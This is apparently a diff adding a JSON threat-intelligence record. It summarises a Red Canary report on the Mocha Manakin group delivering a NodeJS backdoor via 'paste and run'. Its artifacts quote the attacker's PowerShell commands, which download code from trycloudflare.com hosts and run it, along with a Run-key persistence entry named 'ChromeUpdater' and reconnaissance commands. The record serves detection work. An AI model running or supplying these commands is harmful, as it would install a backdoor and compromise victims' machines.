@@ -1,0 +1,71 @@
+{
+ "id": "2025-06-18-red-canary-mocha-manakin-delivers-custom-nodejs-backdoor-via-paste-and-run",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Mocha Manakin delivers custom NodeJS backdoor via paste and run",
+ "url": "https://redcanary.com/blog/threat-intelligence/mocha-manakin-nodejs-backdoor/",
+ "published": "2025-06-18",
+ "summary": "Named by Red Canary, Mocha Manakin uses paste and run with PowerShell to drop a custom NodeJS backdoor that could lead to ransomware",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -NoProfile -Command '$r=iwr 'https://pub-motorola-viking-charger.trycloudflare.com /12341234'-UseBasicParsing;$s=[Text.Encoding]::UTF8.GetStr ing($r.Content);iex $s'",
+   "program": "powershell.exe",
+   "section": "Initial access: Paste and run"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -noprofile -w H -c '$r=iwr https://pilot-agent-false-taken.trycloudflare.com/clou dfla -h @{ 'X-Computer-Name'=$env:COMPUTERNAME };$s=[Text.Encoding]::Utf8.GetString($r.Content);iex $s'",
+   "program": "powershell.exe",
+   "section": "Initial access: Paste and run"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\WINDOWS\\system32\\WindowsPowerShell\\v1.0\\PowerShell.exe",
+   "section": "Initial access: Paste and run"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add 'HKCU\\Software\\Microsoft\\Windows\\Cu rrentVersion\\Run' /v 'ChromeUpdater' /t REG_SZ /d 'C:\\users[redacted]\\AppData\\Roaming \\node-v22.11.0-win-x64\\node.exe C:\\users[redacted]\\AppData\\Roaming\\ node-v22.11.0-win-x64\\2fbjs1z6.log' /f'",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Payload: NodeInitRAT"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -c Get-Service",
+   "program": "powershell.exe",
+   "section": "Payload: NodeInitRAT"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -c 'chcp 65001 > $null 2>&1 ; echo 'version: 000010' ; if ([Security.Principal.WindowsIdentit y]::GetCurrent().Name -match '(?i)SYSTEM') { 'Runas: System' } elseif (([Security.Principal.WindowsPrinci pal] [Security.Principal.WindowsIdentity ]::GetCurrent()).IsInRole([Security .Principal.WindowsBuiltInRole]::Adm inistrator)) { 'Runas: Admin' } else { 'Runas: User' } ; systeminfo ; echo '=-=-=-=-=-' ; tasklist /svc ; echo '=-=-=-=-=-' ; Get-Service | Select-Object -Property Name, DisplayName | Format-List ; echo '=-=-=-=-=-' ; Get-PSDrive -PSProvider FileSystem | Format-Table ; echo '=-=-=-=-=-' ; arp -a'",
+   "program": "powershell.exe",
+   "section": "Payload: NodeInitRAT"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /d /s /c 'net user %USERNAME% /domain'",
+   "program": "cmd.exe",
+   "section": "Payload: NodeInitRAT"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "rundll32.exe C:\\Users\\[redacted]\\AppData\\Roaming \\[a-z0-9]{8}.dll,start",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "Payload: NodeInitRAT"
+  }
+ ]
+}
